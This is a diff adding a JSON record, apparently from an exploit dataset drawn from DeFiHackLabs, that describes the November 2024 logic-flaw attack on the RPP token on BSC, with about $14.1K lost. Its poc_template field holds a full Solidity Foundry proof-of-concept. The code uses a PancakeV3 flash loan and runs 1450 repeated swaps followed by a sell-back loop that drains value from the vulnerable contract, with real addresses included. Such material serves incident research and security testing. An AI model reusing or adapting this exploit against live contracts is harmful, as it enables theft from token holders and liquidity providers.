@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20241105_rpp",
+  "slug": "rpp_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "RPP",
+  "attack_date": "2024-11-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RPP - Logic Flaw - Lost: ~ $14.1K - Lost: ~ $14.1K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ $14.1K\n// Attacker : https://bscscan.com/address/0x709b30b69176a3ccc8ef3bb37219267ee2f5b112\n// Attack Contract : https://bscscan.com/address/0xfebfe8fbe1cbe2fbdcfb8d37331f2c8afd2a4b45\n// Vulnerable Contract : https://bscscan.com/address/0x7d1a69302d2a94620d5185f2d80e065454a35751\n// Attack Tx : https://bscscan.com/tx/0x76c39537374e7fa7f206ed3c99aa6b14ccf1d2dadaabe6139164cc37966e40bd\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x7d1a69302d2a94620d5185f2d80e065454a35751#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1853984974309142768\n// Hacking God : N/A\n\naddress constant PANCAKE_V3_POOL = 0x36696169C63e42cd08ce11f5deeBbCeBae652050;\naddress constant PANCAKE_V2_ROUTER = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\n\naddress constant WBNB_ADDR = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\naddress constant RPP_TOKEN = 0x7d1a69302D2A94620d5185f2d80e065454a35751;\n\ncontract RPP_exp is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 43_752_882 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        // Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = BSC_USD;\n\n        vm.label(PANCAKE_V3_POOL, \"PancakeV3Pool\");\n        vm.label(PANCAKE_V2_ROUTER, \"PancakeSwap: Router v2\");\n\n        vm.label(WBNB_ADDR, \"WBNB\");\n        vm.label(BSC_USD, \"BUSD\");\n        vm.label(RPP_TOKEN, \"RPP\");\n    }\n\n    function testExploit() public balanceLog {\n        AttackContract attackContract = new AttackContract();\n        attackContract.start();\n    }\n\n    receive() external payable {}\n}\n\ncontract AttackContract {\n    address attacker;\n    uint256 borrowedAmount = 1_200_000_000_000_000_000_000_000;\n\n    constructor() {\n        attacker = msg.sender;\n    }\n\n    function start() public {\n        TokenHelper.approveToken(BSC_USD, PANCAKE_V2_ROUTER, type(uint256).max);\n        TokenHelper.approveToken(RPP_TOKEN, PANCAKE_V2_ROUTER, type(uint256).max);\n\n        IPancakeV3PoolActions(PANCAKE_V3_POOL).flash(address(this), borrowedAmount, 0, \"\");\n\n        TokenHelper.transferToken(BSC_USD, attacker, TokenHelper.getTokenBalance(BSC_USD, address(this)));\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) external {\n        uint256 times = 1450; // 1450\n        for (uint256 i = 0; i < times; i++) {\n            address[] memory path = new address[](2);\n            path[0] = BSC_USD;\n            path[1] = RPP_TOKEN;\n            IPancakeRouter(payable(PANCAKE_V2_ROUTER)).swapTokensForExactTokens(\n                99_999_999_999_999_999_999_999,\n                1_200_000_000_000_000_000_000_000,\n                path,\n                address(this),\n                block.timestamp + 100_000_000\n            );\n        }\n\n        while (true) {\n            uint256 rppBalance = TokenHelper.getTokenBalance(RPP_TOKEN, address(this));\n            address[] memory path = new address[](2);\n            path[0] = RPP_TOKEN;\n            path[1] = BSC_USD;\n            IPancakeRouter(payable(PANCAKE_V2_ROUTER)).swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                99_999_999_999_999_999_999_999, 0, path, address(this), block.timestamp + 100_000_000\n            );\n            if (rppBalance <= 134_160_000_000_000_000_000_000_214) break;\n        }\n\n        TokenHelper.transferToken(BSC_USD, PANCAKE_V3_POOL, borrowedAmount + fee0);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-11/RPP_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~ $14.1K"
+  }
+}
